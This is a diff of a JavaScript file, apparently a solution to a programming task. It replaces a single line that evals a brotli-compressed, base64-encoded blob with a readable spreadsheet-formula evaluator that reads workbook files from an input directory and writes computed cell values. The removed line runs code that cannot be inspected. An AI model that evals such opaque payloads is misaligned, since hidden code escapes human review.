@@ -1,1 +1,149 @@
-import{brotliDecompressSync as d}from'node:zlib';import*as fs from'node:fs';eval(d(Buffer.from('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','base64')).toString())
+// w4 tiny-spreadsheet evaluator.
+import * as fs from "node:fs";
+const E=s=>({err:s});
+const[D0,VA,RF,NM,NA,NU,CI]=["#DIV/0!","#VALUE!","#REF!","#NAME?","#N/A","#NUM!","#CIRC!"].map(E);
+const isE=v=>v!==null&&typeof v=="object";const isN=v=>typeof v=="number",isS=v=>typeof v=="string",isB=v=>typeof v=="boolean";
+const NR=/^\s*([+-]?(?:\d+\.?\d*|\.\d+)(?:[eE][+-]?\d+)?)\s*(%?)\s*$/;
+const tn=v=>isN(v)?v:isB(v)?v?1:0:v===null?0:isE(v)?v:(m=>m?+m[1]/(m[2]?100:1):VA)(NR.exec(v));
+const tx=v=>isS(v)?v:v===null?"":isB(v)?v?"TRUE":"FALSE":isE(v)?v:String(Number(v.toPrecision(15)));
+const tb=v=>isB(v)?v:isE(v)?v:v===null?false:isN(v)?v!==0:({true:true,false:false})[v.toLowerCase()]??VA;
+const RK={number:0,string:1,boolean:2};
+function cmp(a,b){
+if(a===null)a=b===null?0:isN(b)?0:isS(b)?"":false;
+if(b===null)b=isN(a)?0:isS(a)?"":false;
+const x=RK[typeof a],y=RK[typeof b];
+if(x!=y)return x<y?-1:1;
+if(x==0)return a<b?-1:a>b?1:0;
+if(x==1)return(a=a.toLowerCase())<(b=b.toLowerCase())?-1:a>b?1:0;
+return a==b?0:a?1:-1;
+}
+const TRE=/\s*(?:(\d+(?:\.\d+)?)|"((?:[^"]|"")*)"|\$?([A-Za-z])\$?(\d+)(?::\$?([A-Za-z])\$?(\d+))?|([A-Za-z]+)|(<>|<=|>=|[-+*/^&=<>%(),:]))/gy;
+const CL=s=>s.toUpperCase().charCodeAt(0)-64;
+const PR={"=":1,"<>":1,"<":1,">":1,"<=":1,">=":1,"&":2,"+":3,"-":3,"*":4,"/":4,"^":5};
+const CM={"=":c=>c==0,"<>":c=>c!=0,"<":c=>c<0,">":c=>c>0,"<=":c=>c<=0,">=":c=>c>=0};
+const unT=(n,f)=>()=>{const v=n();if(isE(v))return v;const x=tn(v);return isE(x)?x:f(x);};
+function bin2(o,l,r){
+l=l();r=r();
+if(isE(l))return l;if(isE(r))return r;
+if(o=="&")return tx(l)+tx(r);
+if(CM[o])return CM[o](cmp(l,r));
+const a=tn(l),b=tn(r);
+if(isE(a))return a;if(isE(b))return b;
+let z;
+if(o=="+")z=a+b;else if(o=="-")z=a-b;else if(o=="*")z=a*b;else if(o=="/"){if(b==0)return D0;z=a/b;}
+else{if(a==0&&b==0)return NU;if(a==0&&b<0)return D0;z=Math.pow(a,b);if(z!==z)return NU;}
+return isFinite(z)?z:NU;}
+function ps(s){
+const T=[...s.matchAll(TRE)];let p=0;const op=()=>T[p]?.[8]??null;
+function ex(mn){
+let l=un();for(;;){const o=op(),pv=PR[o];if(!pv||pv<mn)break;p++;const ll=l,r=ex(pv+1);l=()=>bin2(o,ll,r);}
+return l;
+}
+function un(){
+const o=op();if(o=="-"||o=="+"){p++;const n=un();return o=="-"?unT(n,x=>x==0?0:-x):n;}
+let n=pr();while(op()=="%"){p++;n=unT(n,x=>x/100);}
+return n;
+}
+function pr(){
+const t=T[p++];if(t[1]!==undefined){const v=+t[1];return()=>v;}
+if(t[2]!==undefined){const v=t[2].replaceAll('""','"');return()=>v;}
+if(t[3]!==undefined){
+const a=CL(t[3]),b=+t[4];
+if(t[5]===undefined){const f=()=>cv(a,b);f.r=[a,b,a,b];return f;}
+const c=CL(t[5]),d=+t[6];const f=()=>VA;f.r=[a<c?a:c,b<d?b:d,a>c?a:c,b>d?b:d];return f;
+}
+if(t[7]!==undefined){
+const w=t[7].toUpperCase();
+if(op()=="("){p++;const a=[];if(op()!=")"){a.push(ex(1));while(op()==","){p++;a.push(ex(1));}}p++;return()=>call(w,a);}
+return w=="TRUE"?()=>true:w=="FALSE"?()=>false:()=>NM;
+}
+const e=ex(1);p++;return e;
+}
+return ex(1);}
+let AS,MM,SK;function cv(c,r){
+const k=c*1000+r;
+if(MM.has(k))return MM.get(k);if(!AS.has(k))return null;
+const i=SK.indexOf(k);if(i>=0){for(let j=i;j<SK.length;j++)MM.set(SK[j],CI);return CI;}
+SK.push(k);
+let v=AS.get(k)();SK.pop();
+if(MM.has(k))v=CI;
+if(v===null)v=0;MM.set(k,v);return v;}
+const gv=a=>{
+if(!a.r)return a();
+const[c1,r1,c2,r2]=a.r,o=[];
+for(let r=r1;r<=r2;r++)for(let c=c1;c<=c2;c++)o.push(cv(c,r));
+return o;};function lk(V,v,t){
+let f=-1;
+for(let i=0;i<V.length;i++){
+const x=V[i];
+if(x===null||isE(x)||typeof x!=typeof v)continue;
+const c=cmp(x,v);
+if(t==0&&c==0)return i;
+if(t==1){if(c<=0)f=i;else break;}
+if(t==-1){if(c>=0)f=i;else break;}
+}
+return f;}
+function agg(nm,A){
+let s=0,c=0,lo=1/0,hi=-1/0;const tk=x=>{s+=x;c++;if(x<lo)lo=x;if(x>hi)hi=x;};
+for(const a of A){
+const v=gv(a);
+if(Array.isArray(v)){for(const x of v){if(isE(x))return x;if(isN(x))tk(x);}}
+else{if(isE(v))return v;const x=tn(v);if(isE(x))return x;tk(x);}
+}
+if(nm=="SUM")return isFinite(s)?s:NU;
+if(nm=="AVERAGE")return c?(isFinite(s/c)?s/c:NU):D0;
+return nm=="MIN"?(c?lo:0):(c?hi:0);}
+const TI=a=>{const x=tn(a());return isE(x)?x:Math.trunc(x);};function look(nm,A){
+const L=A.length;
+if(nm=="INDEX"){
+const q=A[0].r;if(!q)return VA;
+const a1=TI(A[1]);if(isE(a1))return a1;
+const w=q[2]-q[0]+1,h=q[3]-q[1]+1,sw=L==2&&h==1&&w>1,row=sw?1:a1,col=sw?a1:L==2?1:TI(A[2]);
+if(isE(col))return col;
+if(row<1||col<1)return VA;if(row>h||col>w)return RF;
+return cv(q[0]+col-1,q[1]+row-1);
+}
+const v=A[0]();
+if(isE(v))return v;if(v===null)return NA;
+const q=A[1].r;if(!q)return VA;
+const w=q[2]-q[0]+1;
+if(nm=="MATCH"){
+let t=1;
+if(L==3){const x=TI(A[2]);if(isE(x))return x;t=x>0?1:x<0?-1:0;}
+const vs=gv(A[1]);if(vs.length/w>1&&w>1)return NA;
+const i=lk(vs,v,t);return i<0?NA:i+1;
+}
+const col=TI(A[2]);if(isE(col))return col;const ap=L==4?tb(A[3]()):true;if(isE(ap))return ap;
+if(col<1)return VA;if(col>w)return RF;
+const fc=[];for(let r=q[1];r<=q[3];r++)fc.push(cv(q[0],r));
+const i=lk(fc,v,ap?1:0);return i<0?NA:cv(q[0]+col-1,q[1]+i);}
+function call(nm,A){
+const L=A.length;
+switch(nm){
+case"SUM":case"AVERAGE":case"MIN":case"MAX":return agg(nm,A);
+case"COUNT":{let n=0;for(const a of A){const v=gv(a);if(Array.isArray(v)){for(const x of v)if(isN(x))n++;}else if(!isE(v)){if(isN(v)||isB(v))n++;else if(isS(v)&&!isE(tn(v)))n++;}}return n;}
+case"CONCAT":{let o="";for(const a of A){const v=gv(a);if(Array.isArray(v)){for(const x of v){if(isE(x))return x;o+=tx(x);}}else{if(isE(v))return v;o+=tx(v);}}return o;}
+case"IF":{const c=tb(A[0]());if(isE(c))return c;return c?A[1]():L==3?A[2]():false;}
+case"VLOOKUP":case"MATCH":case"INDEX":return look(nm,A);
+case"LEFT":case"RIGHT":case"LEN":{
+const s=tx(A[0]());if(isE(s))return s;
+if(nm=="LEN")return s.length;
+const n=L==2?TI(A[1]):1;if(isE(n))return n;
+if(n<0)return VA;return nm=="LEFT"?s.slice(0,n):n==0?"":s.slice(-n);
+}
+case"DATE":{const p=A.map(a=>TI(a));for(const x of p)if(isE(x))return x;if(p[0]<1900||p[0]>9999)return NU;const s=Date.UTC(p[0],p[1]-1,p[2])/864e5+25569;return s<61||s>2958465?NU:s;}
+case"YEAR":case"MONTH":case"DAY":{const x=tn(A[0]());if(isE(x))return x;const s=Math.floor(x);if(s<61||s>2958465)return NU;const d=new Date((s-25569)*864e5);return nm=="YEAR"?d.getUTCFullYear():nm=="MONTH"?d.getUTCMonth()+1:d.getUTCDate();}
+default:return NM;
+}
+}
+const{readdirSync,readFileSync,mkdirSync,writeFileSync}=fs;
+const ID=process.env.MAKEFUN_INPUT_DIR||"/input",OD=process.env.MAKEFUN_OUTPUT_DIR||"/output";for(const id of readdirSync(ID)){
+AS=new Map();MM=new Map();SK=[];const o=[];
+for(const ln of readFileSync(ID+"/"+id+"/workbook.txt","utf8").split("\n")){
+if(!ln)continue;const[rf,ct]=ln.split("\t"),c=CL(rf),r=+rf.slice(1),k=c*1000+r;
+if(ct[0]=="="){AS.set(k,ps(ct.slice(1)));o.push([rf,c,r]);}
+else MM.set(k,ct[0]=="'"?ct.slice(1):ct=="TRUE"?true:ct=="FALSE"?false:/^-?\d+(\.\d+)?$/.test(ct)?+ct:ct);
+}
+const ls=o.map(([rf,c,r])=>{const v=cv(c,r);return rf+"\t"+(isE(v)?v.err:isB(v)?v?"TRUE":"FALSE":isS(v)?JSON.stringify(v):String(v));});
+mkdirSync(OD+"/"+id,{recursive:true});writeFileSync(OD+"/"+id+"/values.txt",ls.join("\n")+"\n");
+}
